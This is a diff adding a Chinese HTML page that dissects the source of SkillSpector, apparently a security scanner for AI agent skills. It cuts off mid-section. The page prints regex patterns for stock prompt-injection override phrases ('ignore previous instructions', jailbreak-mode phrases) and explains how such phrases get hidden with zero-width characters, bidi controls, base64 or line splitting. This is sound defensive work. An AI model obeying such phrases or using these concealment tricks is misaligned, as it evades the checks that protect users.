@@ -1,0 +1,710 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SkillSpector 源码剖析</title>
+<style>
+:root{
+  --bg:#0d1117; --panel:#151b23; --panel2:#1b222c; --line:#2a323d;
+  --fg:#e6edf3; --muted:#8b98a5; --green:#76b900; --green2:#a3d900;
+  --red:#ff6b5e; --amber:#f2b134; --blue:#58a6ff; --purple:#bc8cff;
+}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+  font-family:-apple-system,"Segoe UI","Noto Sans SC","PingFang SC",sans-serif;
+  line-height:1.75;font-size:16px;-webkit-font-smoothing:antialiased}
+.wrap{max-width:1080px;margin:0 auto;padding:56px 28px 80px}
+h1{font-size:33px;letter-spacing:-.5px;margin:0 0 10px;line-height:1.28}
+h2{font-size:22px;margin:58px 0 14px;padding-left:12px;border-left:3px solid var(--green)}
+h3{font-size:16.5px;margin:26px 0 8px;color:var(--green2)}
+.sub{color:var(--muted);font-size:14px}
+.lead{color:#c9d3dd;margin:18px 0 0}
+.tags{margin:18px 0 0}
+.tag{display:inline-block;font-size:12px;padding:3px 10px;border:1px solid var(--line);
+  border-radius:99px;color:var(--muted);margin:0 8px 8px 0}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:20px 22px;margin:18px 0}
+.card.thin{padding:14px 18px}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+@media(max-width:820px){.grid2{grid-template-columns:1fr}}
+code{font-family:"JetBrains Mono","SFMono-Regular",Consolas,monospace;font-size:13px}
+pre{background:#0a0e13;border:1px solid var(--line);border-radius:10px;padding:16px 18px;overflow-x:auto;margin:14px 0;line-height:1.6}
+pre .p{color:var(--muted)}
+pre .k{color:var(--purple)}
+pre .s{color:var(--green2)}
+pre .c{color:#61707f}
+table{width:100%;border-collapse:collapse;margin:16px 0;font-size:14px}
+th,td{border:1px solid var(--line);padding:9px 12px;text-align:left;vertical-align:top}
+th{background:var(--panel2);color:#c9d3dd;font-weight:600;font-size:13.5px}
+td.mono{font-family:"JetBrains Mono",Consolas,monospace;font-size:12.5px;color:var(--green2);white-space:nowrap}
+.callout{border-left:3px solid var(--amber);background:#1d1a12;padding:14px 18px;border-radius:0 10px 10px 0;margin:18px 0;font-size:14.5px}
+.callout.good{border-color:var(--green);background:#141c10}
+.callout.bad{border-color:var(--red);background:#201413}
+.diagram{margin:22px 0 4px}
+.dcap{color:var(--muted);font-size:13px;text-align:center;margin:6px 0 30px}
+ul,ol{margin:10px 0;padding-left:22px}
+li{margin:6px 0}
+.badge{font-size:11.5px;padding:2px 7px;border-radius:5px;font-family:"JetBrains Mono",monospace}
+.b-crit{background:#3d1414;color:#ff8a80;border:1px solid #5c2020}
+.b-high{background:#3a2410;color:#ffc078;border:1px solid #57371a}
+.b-med{background:#2f2a10;color:#e3cf68;border:1px solid #4a421c}
+.b-low{background:#14231a;color:#7ee2a8;border:1px solid #1e3a2b}
+.bar{margin:10px 0}
+.bar .row{display:flex;align-items:center;gap:12px;margin:7px 0;font-size:13.5px}
+.bar .nm{width:92px;color:#c9d3dd;font-family:"JetBrains Mono",monospace;font-size:12.5px}
+.bar .tr{flex:1;height:14px;background:#0a0e13;border:1px solid var(--line);border-radius:4px;overflow:hidden}
+.bar .fl{height:100%;border-radius:3px}
+.foot{margin-top:64px;padding-top:18px;border-top:1px solid var(--line);color:var(--muted);font-size:13px}
+.mono-sm{font-family:"JetBrains Mono",Consolas,monospace;font-size:12.5px;color:#9fb0c0}
+.path{font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--blue)}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<h1>SkillSpector 源码剖析</h1>
+<div class="sub">NVIDIA/SkillSpector v2.13.7 · Apache-2.0 · Python 3.12+ · LangGraph · 行号基于 main 分支本地实读</div>
+<div class="tags">
+  <span class="tag">StateGraph 并行 fan-out</span>
+  <span class="tag">27 analyzer + 1 dependency 节点</span>
+  <span class="tag">Inspection Ledger 完整性账本</span>
+  <span class="tag">regex / AST / 污点 / YARA / OSV</span>
+  <span class="tag">LLM 语义层可选</span>
+</div>
+
+<p class="lead">它的工程价值不在"规则多"，而在三件事：<b>把检查拆成可并行的独立节点</b>、<b>用账本记录"哪块内容其实没被检查过"</b>、<b>用一套可复算的打分把结论收敛成 0–100 加一句装不装</b>。下面按源码真实调用顺序拆。</p>
+
+<h2>一、整体拓扑：fan-out / fan-in 的 LangGraph 图</h2>
+
+<div class="diagram">
+<svg viewBox="0 0 1000 800" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,Noto Sans SC,sans-serif">
+  <defs>
+    <marker id="ar" markerWidth="9" markerHeight="9" refX="7" refY="4.5" orient="auto">
+      <path d="M0,0 L9,4.5 L0,9 z" fill="#4b5a6b"/></marker>
+    <marker id="arG" markerWidth="9" markerHeight="9" refX="7" refY="4.5" orient="auto">
+      <path d="M0,0 L9,4.5 L0,9 z" fill="#76b900"/></marker>
+  </defs>
+
+  <circle cx="500" cy="24" r="11" fill="#76b900"/>
+  <text x="500" y="28" text-anchor="middle" font-size="10.5" fill="#0b1200" font-weight="700">S</text>
+  <line x1="500" y1="36" x2="500" y2="56" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <rect x="360" y="58" width="280" height="48" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="79" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">resolve_input</text>
+  <text x="500" y="96" text-anchor="middle" font-size="10.5" fill="#8b98a5">Git URL / zip / 单文件 / 目录 → 本地目录</text>
+
+  <line x1="500" y1="106" x2="500" y2="124" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <rect x="360" y="126" width="280" height="48" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="147" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">build_context</text>
+  <text x="500" y="164" text-anchor="middle" font-size="10.5" fill="#8b98a5">清点 artifact · 分类 · 缓存字节 · 解析 frontmatter</text>
+
+  <line x1="500" y1="174" x2="500" y2="192" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <rect x="360" y="194" width="280" height="48" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="215" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">inspect_dependencies</text>
+  <text x="500" y="232" text-anchor="middle" font-size="10.5" fill="#8b98a5">依赖内容检查（也在 guard 包裹内）</text>
+
+  <line x1="500" y1="242" x2="500" y2="266" stroke="#76b900" stroke-width="2" marker-end="url(#arG)"/>
+  <text x="512" y="258" font-size="10.5" fill="#a3d900">fan-out ×27（同一 superstep 并行）</text>
+
+  <rect x="96" y="268" width="808" height="212" rx="12" fill="#10161d" stroke="#2a323d" stroke-dasharray="5 5"/>
+  <text x="112" y="286" font-size="10.5" fill="#61707f">ANALYZER_NODES —— pkgutil 自动发现，全部包一层 guard_analyzer_node</text>
+
+  <!-- 18 chips: 3 cols x 6 rows -->
+  <g font-size="10.5">
+    <!-- row1 -->
+    <rect x="112" y="296" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="312" fill="#e6edf3">P1/P2/P9 提示注入 · 隐藏指令</text>
+    <rect x="376" y="296" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="312" fill="#e6edf3">E1–E5 数据外泄</text>
+    <rect x="640" y="296" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="650" y="312" fill="#e6edf3">PE1–PE5 提权</text>
+    <!-- row2 -->
+    <rect x="112" y="326" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="342" fill="#e6edf3">EA1–EA5 过度代理</text>
+    <rect x="376" y="326" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="342" fill="#e6edf3">TM1–TM4 工具滥用</text>
+    <rect x="640" y="326" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="650" y="342" fill="#e6edf3">SC1–SC9 · TR1–TR3 供应链</text>
+    <!-- row3 -->
+    <rect x="112" y="356" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="372" fill="#e6edf3">MP1–MP3 记忆投毒</text>
+    <rect x="376" y="356" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="372" fill="#e6edf3">OH1–OH3 输出处理</text>
+    <rect x="640" y="356" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="650" y="372" fill="#e6edf3">RA1–RA2 · AS1–AS3 失控/窥探</text>
+    <!-- row4 -->
+    <rect x="112" y="386" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="402" fill="#e6edf3">P6–P8 系统提示泄露</text>
+    <rect x="376" y="386" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="402" fill="#e6edf3">TT1–TT6 Python AST 污点</text>
+    <rect x="640" y="386" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="650" y="402" fill="#e6edf3">BH1–BH4 捆绑可执行面</text>
+    <!-- row5 -->
+    <rect x="112" y="416" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="432" fill="#e6edf3">LP1–LP4 MCP 最小权限</text>
+    <rect x="376" y="416" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="432" fill="#e6edf3">TP1–TP4 MCP 工具投毒</text>
+    <rect x="640" y="416" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="650" y="432" fill="#e6edf3">RP1–RP3 MCP rug-pull</text>
+    <!-- row6 -->
+    <rect x="112" y="446" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="122" y="462" fill="#e6edf3">YARA：恶意/矿机/黑客工具/webshell</text>
+    <rect x="376" y="446" width="248" height="24" rx="5" fill="#1b222c" stroke="#39434f"/>
+    <text x="386" y="462" fill="#e6edf3">完整性/角色/SSRF/反序列化</text>
+    <rect x="640" y="446" width="248" height="24" rx="5" fill="#241a2c" stroke="#5a3d70"/>
+    <text x="650" y="462" fill="#bc8cff">semantic_* ×3（LLM，可选）</text>
+  </g>
+
+  <line x1="500" y1="480" x2="500" y2="504" stroke="#76b900" stroke-width="2" marker-end="url(#arG)"/>
+  <text x="512" y="498" font-size="10.5" fill="#a3d900">fan-in：findings + ledger 事件按 reducer 合并</text>
+
+  <rect x="360" y="506" width="280" height="48" rx="9" fill="#221a2c" stroke="#5a3d70"/>
+  <text x="500" y="527" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">meta_analyzer</text>
+  <text x="500" y="544" text-anchor="middle" font-size="10.5" fill="#8b98a5">逐文件 LLM 复核：降噪 / 补上下文 / 调置信</text>
+
+  <line x1="500" y1="554" x2="500" y2="572" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <rect x="360" y="574" width="280" height="48" rx="9" fill="#1b222c" stroke="#76b900"/>
+  <text x="500" y="595" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">finalize_inspection_ledger</text>
+  <text x="500" y="612" text-anchor="middle" font-size="10.5" fill="#8b98a5">结算覆盖率 · is_complete · 降级为 fail-closed</text>
+
+  <line x1="500" y1="622" x2="500" y2="640" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <rect x="360" y="642" width="280" height="48" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="663" text-anchor="middle" font-size="14" fill="#e6edf3" font-weight="600">report</text>
+  <text x="500" y="680" text-anchor="middle" font-size="10.5" fill="#8b98a5">评分 + 严重度带 + 推荐 + 四种渲染</text>
+
+  <line x1="500" y1="690" x2="500" y2="706" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+  <circle cx="500" cy="716" r="10" fill="#76b900"/>
+  <text x="500" y="720" text-anchor="middle" font-size="10" fill="#0b1200" font-weight="700">E</text>
+
+  <line x1="500" y1="726" x2="500" y2="736" stroke="#4b5a6b" stroke-width="1.5"/>
+  <line x1="185" y1="736" x2="815" y2="736" stroke="#4b5a6b" stroke-width="1.5"/>
+  <line x1="185" y1="736" x2="185" y2="752" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+  <line x1="395" y1="736" x2="395" y2="752" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+  <line x1="605" y1="736" x2="605" y2="752" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+  <line x1="815" y1="736" x2="815" y2="752" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#ar)"/>
+
+  <g font-size="11">
+    <rect x="95" y="754" width="180" height="40" rx="7" fill="#1b222c" stroke="#39434f"/>
+    <text x="185" y="771" text-anchor="middle" fill="#e6edf3">terminal（人读）</text>
+    <text x="185" y="786" text-anchor="middle" fill="#8b98a5" font-size="10">rich 表格 + 完整性摘要</text>
+
+    <rect x="305" y="754" width="180" height="40" rx="7" fill="#1b222c" stroke="#39434f"/>
+    <text x="395" y="771" text-anchor="middle" fill="#e6edf3">JSON（机器）</text>
+    <text x="395" y="786" text-anchor="middle" fill="#8b98a5" font-size="10">结构化 + 可复算</text>
+
+    <rect x="515" y="754" width="180" height="40" rx="7" fill="#1b222c" stroke="#39434f"/>
+    <text x="605" y="771" text-anchor="middle" fill="#e6edf3">Markdown（评审）</text>
+    <text x="605" y="786" text-anchor="middle" fill="#8b98a5" font-size="10">给人看的报告包</text>
+
+    <rect x="725" y="754" width="180" height="40" rx="7" fill="#1b222c" stroke="#39434f"/>
+    <text x="815" y="771" text-anchor="middle" fill="#e6edf3">SARIF（CI/IDE）</text>
+    <text x="815" y="786" text-anchor="middle" fill="#8b98a5" font-size="10">代码扫描系统可读</text>
+  </g>
+</svg>
+</div>
+<div class="dcap">图 1 · 图拓扑：单入口 → 并行 27 个 analyzer → 单点汇总 → 结账 → 渲染。<span class="mono-sm">graph.py</span> 只写了 9 条边。</div>
+
+<pre><span class="c"># src/skillspector/graph.py:86-101</span>
+workflow.add_edge(START, <span class="s">"resolve_input"</span>)
+workflow.add_edge(<span class="s">"resolve_input"</span>, <span class="s">"build_context"</span>)
+workflow.add_edge(<span class="s">"build_context"</span>, <span class="s">"inspect_dependencies"</span>)
+<span class="k">for</span> analyzer_id <span class="k">in</span> wired_analyzers:                    <span class="c"># ← 27 个，动态发现</span>
+    workflow.add_edge(<span class="s">"inspect_dependencies"</span>, analyzer_id)
+    workflow.add_edge(analyzer_id, <span class="s">"meta_analyzer"</span>)   <span class="c"># ← 全部汇聚到同一个点</span>
+workflow.add_edge(<span class="s">"meta_analyzer"</span>, <span class="s">"finalize_inspection_ledger"</span>)
+workflow.add_edge(<span class="s">"finalize_inspection_ledger"</span>, <span class="s">"report"</span>)
+workflow.add_edge(<span class="s">"report"</span>, END)</pre>
+
+<p>两个细节值得注意：</p>
+<ul>
+<li><b>节点不是手写清单</b>，而是 <span class="path">nodes/analyzers/__init__.py</span> 用 <code>pkgutil.iter_modules</code> 扫包，凡是模块里同时有 <code>ANALYZER_ID</code> 和 <code>node</code> 就自动挂进图。源码注释写得很直白：<i>"Since analyzers run in parallel, execution order does not matter."</i> 加一个新检测器 = 加一个文件，不改图。</li>
+<li><b>每个节点都被 <code>guard_analyzer_node</code> 包一层</b>（<span class="path">inspection_ledger.py:1796</span>）：异常不会让整个扫描崩掉，而是转换成"该文件 × 该分析器 = FAILED"的账本事件。这是它能"永不空手而归"的地基。</li>
+</ul>
+
+<h2>二、输入层：先把不可信输入物化成可数的目录</h2>
+
+<div class="grid2">
+<div class="card thin">
+<h3 style="margin-top:0">resolve_input（144 行）</h3>
+<p style="font-size:14px;color:#c9d3dd;margin:6px 0">只干一件事：把 Git URL / file URL / zip / 单个 .md / 目录，统一落成本地一个目录 <code>skill_path</code>；若是临时物化的，记下 <code>temp_dir_for_cleanup</code> 交给 CLI 收尾。</p>
+</div>
+<div class="card thin">
+<h3 style="margin-top:0">build_context（4061 行，最重）</h3>
+<p style="font-size:14px;color:#c9d3dd;margin:6px 0">清点全部文件 → <code>classify_artifact</code> 分类 → <code>file_cache</code> 缓存字节 → 解析 frontmatter（YAML）→ <code>iter_allowed_tools_entries</code> 提取声明权限 → 递归检查嵌套归档。</p>
+</div>
+</div>
+
+<table>
+<tr><th style="width:34%">预算 / 上限</th><th style="width:26%">值</th><th>作用</th></tr>
+<tr><td>工作流总时限</td><td class="mono">1080 s（<span class="mono-sm">SKILLSPECTOR_MAX_WORKFLOW_SECONDS</span>）</td><td>单一 budget 对象贯穿所有节点，网络下载也计入</td></tr>
+<tr><td>总字节</td><td class="mono">64 MB</td><td>超限即记账 <code>size_limit</code>，不静默跳过</td></tr>
+<tr><td>artifact 数</td><td class="mono">10 000</td><td>防目录炸弹 / 归档展开爆炸</td></tr>
+<tr><td>账本事件</td><td class="mono">100 000（可配至 1 000 000）</td><td>够细才有"覆盖率"可算</td></tr>
+<tr><td>单分析器 findings</td><td class="mono">10 000</td><td><code>MAX_FINDINGS_PER_ANALYZER</code></td></tr>
+</table>
+
+<div class="callout good">
+<b>安全细节</b>：所有文件读取走 <code>_open_regular_file_no_follow</code>（<span class="path">input_handler.py</span>），拒绝符号链接跟随、拒绝非常规文件；zip 成员按虚拟路径检查（防 zip-slip）。这是"扫描器自己不能变成攻击面"的基本功。
+</div>
+
+<h2>三、单文件怎么被"看见"：多视图文本</h2>
+
+<p>整个检测体系最容易被绕过的地方，是"同一段字节有多种解读"。SkillSpector 的做法是：<b>同一个 artifact 同时投影出多个文本视图，让每种视图都过一遍规则</b>。</p>
+
+<div class="diagram">
+<svg viewBox="0 0 1000 700" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,Noto Sans SC,sans-serif">
+  <defs><marker id="a2" markerWidth="9" markerHeight="9" refX="7" refY="4.5" orient="auto">
+    <path d="M0,0 L9,4.5 L0,9 z" fill="#4b5a6b"/></marker></defs>
+
+  <rect x="150" y="16" width="700" height="46" rx="8" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="37" text-anchor="middle" font-size="13.5" fill="#e6edf3" font-weight="600">artifact 原始字节 + 相对路径身份（canonical cache）</text>
+  <text x="500" y="53" text-anchor="middle" font-size="10.5" fill="#8b98a5">同一份内容，从 URL / zip / 目录进来都归一到同一身份，防止"换个壳就绕过"</text>
+
+  <line x1="500" y1="62" x2="500" y2="86" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a2)"/>
+
+  <rect x="150" y="88" width="700" height="44" rx="8" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="108" text-anchor="middle" font-size="13" fill="#e6edf3">classify_artifact → 文本 / 二进制 / 归档 / 可执行</text>
+  <text x="500" y="124" text-anchor="middle" font-size="10.5" fill="#8b98a5">决定"能不能分析"，以及"不能分析时要记什么账"</text>
+
+  <line x1="500" y1="132" x2="500" y2="156" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a2)"/>
+
+  <rect x="60" y="158" width="880" height="132" rx="11" fill="#10161d" stroke="#2a323d" stroke-dasharray="5 5"/>
+  <text x="76" y="176" font-size="10.5" fill="#61707f">security_text_views() —— 一次投影出 5 种视图，同一套规则各跑一遍</text>
+
+  <g font-size="10.5">
+    <rect x="76" y="184" width="160" height="44" rx="6" fill="#1b222c" stroke="#39434f"/>
+    <text x="156" y="202" text-anchor="middle" fill="#e6edf3">normalized</text>
+    <text x="156" y="218" text-anchor="middle" fill="#8b98a5" font-size="9.5">常规文本视图</text>
+
+    <rect x="246" y="184" width="160" height="44" rx="6" fill="#1b222c" stroke="#39434f"/>
+    <text x="326" y="202" text-anchor="middle" fill="#e6edf3">zero-width 剥离</text>
+    <text x="326" y="218" text-anchor="middle" fill="#8b98a5" font-size="9.5">拆字绕过 / 隐形字符</text>
+
+    <rect x="416" y="184" width="160" height="44" rx="6" fill="#1b222c" stroke="#39434f"/>
+    <text x="496" y="202" text-anchor="middle" fill="#e6edf3">bidi 控制符</text>
+    <text x="496" y="218" text-anchor="middle" fill="#8b98a5" font-size="9.5">Trojan Source</text>
+
+    <rect x="586" y="184" width="160" height="44" rx="6" fill="#1b222c" stroke="#39434f"/>
+    <text x="666" y="202" text-anchor="middle" fill="#e6edf3">解码视图</text>
+    <text x="666" y="218" text-anchor="middle" fill="#8b98a5" font-size="9.5">base64 / UTF-16</text>
+
+    <rect x="756" y="184" width="160" height="44" rx="6" fill="#1b222c" stroke="#39434f"/>
+    <text x="836" y="202" text-anchor="middle" fill="#e6edf3">OMS 投影</text>
+    <text x="836" y="218" text-anchor="middle" fill="#8b98a5" font-size="9.5">同形字归一</text>
+
+    <text x="76" y="252" fill="#61707f" font-size="10">另有 binary_instruction_view()：可执行文件里被引用/内联的字符串也要过指令类规则；再叠加一份"按行重建"，对抗把一句话拆成多行。</text>
+    <text x="76" y="272" fill="#61707f" font-size="10">该重建会产生 obfuscated_instruction_text 账本事件 —— 记录"这段文本我做了推断"，而不是硬造一条 finding。</text>
+  </g>
+
+  <line x1="500" y1="290" x2="500" y2="314" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a2)"/>
+
+  <rect x="230" y="316" width="540" height="44" rx="8" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="336" text-anchor="middle" font-size="13" fill="#e6edf3">规则族匹配：regex（regex 库）/ YARA / Python AST / JS AST</text>
+  <text x="500" y="352" text-anchor="middle" font-size="10.5" fill="#8b98a5">每条规则自带 confidence（0.6–0.95），不是一律 1.0</text>
+
+  <line x1="500" y1="360" x2="500" y2="384" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a2)"/>
+
+  <rect x="230" y="386" width="540" height="44" rx="8" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="406" text-anchor="middle" font-size="13" fill="#e6edf3">AnalyzerFinding → Finding（补 severity / evidence / occurrence）</text>
+  <text x="500" y="422" text-anchor="middle" font-size="10.5" fill="#8b98a5">同时算 match_fingerprint = sha256(rule_id + 归一化命中文本)</text>
+
+  <line x1="500" y1="430" x2="500" y2="454" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a2)"/>
+
+  <rect x="230" y="456" width="540" height="44" rx="8" fill="#1b222c" stroke="#39434f"/>
+  <text x="500" y="476" text-anchor="middle" font-size="13" fill="#e6edf3">deduplicate：同指纹 / 同规则同文件 合并为带 occurrences 的一条</text>
+  <text x="500" y="492" text-anchor="middle" font-size="10.5" fill="#8b98a5">随后套 suppression baseline（已知可接受项可抑制，但仍进报告计数）</text>
+
+  <line x1="500" y1="500" x2="500" y2="524" stroke="#76b900" stroke-width="2" marker-end="url(#a2)"/>
+
+  <rect x="230" y="526" width="540" height="44" rx="8" fill="#141c10" stroke="#76b900"/>
+  <text x="500" y="546" text-anchor="middle" font-size="13" fill="#e6edf3" font-weight="600">_compute_risk_score → 0–100 + 严重度带 + SAFE / CAUTION / DO_NOT_INSTALL</text>
+  <text x="500" y="562" text-anchor="middle" font-size="10.5" fill="#8b98a5">同时输出 coverage、未检查文件数、limitations</text>
+
+  <text x="500" y="606" text-anchor="middle" font-size="10.5" fill="#61707f">注意这条链上没有"通过/不通过"的中间判定，判定只在最后一步发生</text>
+  <text x="500" y="628" text-anchor="middle" font-size="10.5" fill="#61707f">所有中间状态（未读、截断、解码失败、LLM 拒答）都以账本事件形式保留</text>
+</svg>
+</div>
+<div class="dcap">图 2 · 单 artifact 从字节到评分的完整链路</div>
+
+<h3>为什么"多视图"是这套设计的核心</h3>
+<p>因为 skill 的攻击面几乎全在<b>文本语义</b>上：一句"忽略之前所有指令"，可以用零宽字符隔开、可以写进 HTML 注释、可以用 bidi 控制符倒序、可以 base64 裹一层、也可以把每个词拆成单独一行。规则本身写得再好，视图不够就注定漏。源码在 <span class="path">static_runner.py</span> 里把这些视图做成了统一入口，规则模块只关心"在给定视图里匹配什么"。</p>
+
+<h2>四、规则族谱：编号不是装饰，是严重度契约</h2>
+
+<table>
+<tr><th style="width:15%">前缀</th><th style="width:31%">来源模块</th><th>检测对象</th></tr>
+<tr><td class="mono">P1–P3</td><td>static_patterns_prompt_injection</td><td>指令覆盖（"ignore previous instructions"）、隐藏指令、外泄命令</td></tr>
+<tr><td class="mono">P5</td><td>static_patterns_harmful_content</td><td>有害内容诱导</td></tr>
+<tr><td class="mono">P6–P8</td><td>static_patterns_system_prompt_leakage</td><td>套取系统提示 / 内部配置</td></tr>
+<tr><td class="mono">P9</td><td>prompt_injection + mcp_tool_poisoning</td><td>空白填充 / 超长空白藏字（跳过 .min.js、lock 等生成物）</td></tr>
+<tr><td class="mono">E1–E5</td><td>static_patterns_data_exfiltration</td><td>把会话/上下文/凭据"发送到"外部</td></tr>
+<tr><td class="mono">PE1–PE5</td><td>static_patterns_privilege_escalation</td><td>提权，含 Docker socket 访问</td></tr>
+<tr><td class="mono">EA1–EA5</td><td>static_patterns_excessive_agency</td><td>声明范围外的自主行动</td></tr>
+<tr><td class="mono">TM1–TM4</td><td>tool_misuse + python_shell_truthiness</td><td>工具滥用；Python/Shell 真值判断写错导致命令意外执行</td></tr>
+<tr><td class="mono">SC1–SC9</td><td>static_patterns_supply_chain</td><td>依赖投毒、下载即执行、不可审计的安装源（SC8/SC9 带硬下限，见第六节）</td></tr>
+<tr><td class="mono">TR1–TR3</td><td>static_patterns_supply_chain</td><td>触发词 / 触发器相关供应链风险</td></tr>
+<tr><td class="mono">MP1–MP3</td><td>static_patterns_memory_poisoning</td><td>往长期记忆里写指令</td></tr>
+<tr><td class="mono">OH1–OH3</td><td>static_patterns_output_handling</td><td>输出未转义直接进 shell / 模板</td></tr>
+<tr><td class="mono">RA1–RA2</td><td>static_patterns_rogue_agent</td><td>失控 agent 行为</td></tr>
+<tr><td class="mono">AS1–AS3</td><td>static_patterns_agent_snooping</td><td>窥探 agent 生态（读别的 skill、翻其他 agent 的配置）</td></tr>
+<tr><td class="mono">TT1–TT6</td><td>behavioral_taint_tracking</td><td>Python 数据流：凭据/文件 → 网络/exec/写盘</td></tr>
+<tr><td class="mono">BH1–BH4</td><td>bundled_execution_surface</td><td>捆绑的可执行面（含"证明闭环"的分级）</td></tr>
+<tr><td class="mono">LP1–LP4</td><td>mcp_least_privilege</td><td>MCP 声明权限 vs 代码实际能力不匹配</td></tr>
+<tr><td class="mono">TP1–TP4</td><td>mcp_tool_poisoning</td><td>tool description 里塞隐藏指令（含 Unicode 检测）</td></tr>
+<tr><td class="mono">RP1–RP3</td><td>mcp_rug_pull</td><td>版本升级后能力突变（rug pull）</td></tr>
+</table>
+
+<div class="callout">
+<b>编号是跨模块共享的</b>：P9 同时出现在提示注入和 MCP 投毒两个分析器里，TM1 同时属于工具滥用和 Python/Shell 真值检查。这意味着同一条规则可能在多个节点命中——去重和"每规则最多计 3 次"的评分设计正好对应这一点。
+</div>
+
+<h2>五、静态引擎：置信度与指纹</h2>
+
+<p><span class="path">static_patterns_prompt_injection.py</span> 里规则长这样，权重直接写在元组里：</p>
+
+<pre><span class="c"># P1: Instruction Override —— 每条 (正则, confidence)</span>
+P1_PATTERNS = [
+    (<span class="s">r"ignore\s+(?:all\s+)?previous\s+instructions?"</span>, 0.8),
+    (<span class="s">r"ignore\s+(?:all\s+)?(?:safety|security)\s+(?:rules?|constraints?|guidelines?)"</span>, 0.9),
+    (<span class="s">r"override\s+(?:safety|security|system)"</span>, 0.9),
+    (<span class="s">r"bypass\s+(?:safety|security|restrictions?|constraints?)"</span>, 0.9),
+    (<span class="s">r"you\s+are\s+now\s+(?:in\s+)?(?:jailbreak|unrestricted|unfiltered)\s+mode"</span>, 0.95),
+    (<span class="s">r"your\s+new\s+(?:instructions?|rules?)\s+are"</span>, 0.6),   <span class="c"># 更低，因为正常文档也可能这么写</span>
+    ...
+]</pre>
+
+<p>置信度不是装饰：它最终会乘进分数（见第六节），也是 meta_analyzer 复核的重点字段。指纹则是另一套用途——<b>让"同一条命中"在跨分析器、跨视图重复出现时能被识别为一条</b>：</p>
+
+<pre><span class="c"># src/skillspector/models.py:45 —— 实读原文</span>
+<span class="k">def</span> compute_match_fingerprint(rule_id: str, matched_text: str) -> str:
+    <span class="c">"""Return the canonical SHA-256 identity for one rule-bound match."""</span>
+    normalized = <span class="s">" "</span>.join(matched_text.strip().split())   <span class="c"># 只把连续空白折叠成单空格</span>
+    <span class="k">return</span> sha256(<span class="s">f"{rule_id}\x1f{normalized}"</span>.encode()).hexdigest()</pre>
+
+<p>还有一个很实用的取舍：<b>shell 命令必须写在代码块里才检查</b>。正文里出现命令样式会被记为 <code>unsupported_prose_command_pattern</code> 并提示"把命令放进代码块"，而不是猜。这是对"误报成本"的正面承认。</p>
+
+<h2>六、AST 与污点：真正的数据流分析</h2>
+
+<p>纯正则只能看"词"，看不了"流向"。<span class="path">behavioral_taint_tracking.py</span> 用 Python <code>ast</code> 构建 source → sink 的流，规则 TT1–TT6：</p>
+
+<div class="grid2">
+<div class="card thin">
+<h3 style="margin-top:0">source（污点源）</h3>
+<ul style="font-size:13.5px">
+<li><code>os.environ</code> / <code>os.environ.get</code> / <code>os.getenv</code> —— 凭据</li>
+<li><code>open</code> / <code>Path.read_text</code> / <code>read_bytes</code> —— 本地文件</li>
+<li>网络输入</li>
+</ul>
+</div>
+<div class="card thin">
+<h3 style="margin-top:0">sink（汇点）</h3>
+<ul style="font-size:13.5px">
